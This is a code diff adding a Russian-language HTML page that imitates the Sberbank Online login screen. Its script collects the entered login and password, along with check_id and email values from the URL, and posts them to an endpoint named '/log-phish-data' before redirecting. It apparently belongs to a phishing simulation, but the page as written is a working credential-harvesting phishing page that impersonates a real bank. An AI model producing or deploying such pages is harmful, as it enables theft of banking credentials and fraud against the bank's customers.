@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Вход в Сбербанк Онлайн</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f5f5f5;
+            margin: 0;
+            padding: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        
+        .login-container {
+            background-color: white;
+            border-radius: 8px;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+            width: 400px;
+            padding: 30px;
+        }
+        
+        .logo {
+            text-align: center;
+            margin-bottom: 25px;
+        }
+        
+        .logo img {
+            height: 40px;
+        }
+        
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            font-weight: bold;
+            color: #333;
+        }
+        
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #ddd;
+            border-radius: 4px;
+            box-sizing: border-box;
+            font-size: 16px;
+        }
+        
+        .login-btn {
+            width: 100%;
+            padding: 14px;
+            background-color: #21a038;
+            color: white;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            cursor: pointer;
+            font-weight: bold;
+            margin-top: 10px;
+        }
+        
+        .login-btn:hover {
+            background-color: #1d8d32;
+        }
+        
+        .links {
+            margin-top: 20px;
+            text-align: center;
+            font-size: 14px;
+        }
+        
+        .links a {
+            color: #21a038;
+            text-decoration: none;
+            margin: 0 10px;
+        }
+        
+        .links a:hover {
+            text-decoration: underline;
+        }
+        
+        .security-notice {
+            margin-top: 30px;
+            font-size: 12px;
+            color: #777;
+            text-align: center;
+        }
+    </style>
+</head>
+<body>
+    <div class="login-container">
+        <div class="logo">
+    <!-- Выберите один из вариантов -->
+            <div style="font-size: 72px; font-weight: bold; color: #21a038;">СБЕРБАНК</div>
+        </div>  
+        <form id="loginForm">
+            <div class="form-group">
+                <label for="login">Логин</label>
+                <input type="text" id="login" placeholder="Логин или телефон" required>
+            </div>
+            
+            <div class="form-group">
+                <label for="password">Пароль</label>
+                <input type="password" id="password" placeholder="Пароль" required>
+            </div>
+            
+            <button type="submit" class="login-btn">Войти</button>
+        </form>
+        
+
+        <script>
+            document.getElementById('loginForm').addEventListener('submit', function(e) {
+              e.preventDefault();
+          
+              const data = {
+                login: document.getElementById('login').value,
+                password: document.getElementById('password').value,
+                check_id: new URLSearchParams(window.location.search).get('check_id'),
+                email: new URLSearchParams(window.location.search).get('email')
+              };
+          
+              console.log('Отправляем данные:', data);
+          
+              fetch('/log-phish-data', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+              })
+              .then(response => {
+                if (!response.ok) {
+                  throw new Error('Сервер вернул ошибку: ' + response.status);
+                }
+                return response.json(); // если сервер возвращает JSON
+              })
+              .then(result => {
+                console.log('Ответ сервера:', result);
+                // После успешной отправки — редирект
+                window.location.href = 'http://localhost:3000/';
+              })
+              .catch(error => {
+                console.error('Ошибка при отправке данных:', error);
+                alert('Ошибка при отправке данных. Попробуйте позже.');
+              });
+            });
+          </script>
+
+
+
+
+        <div class="links">
+            <a href="#">Зарегистрироваться</a>
+            <a href="#">Забыли пароль?</a>
+        </div>
+        
+        <div class="security-notice">
+            <p>Мы заботимся о безопасности ваших данных</p>
+        </div>
+    </div>
+</body>
+</html>
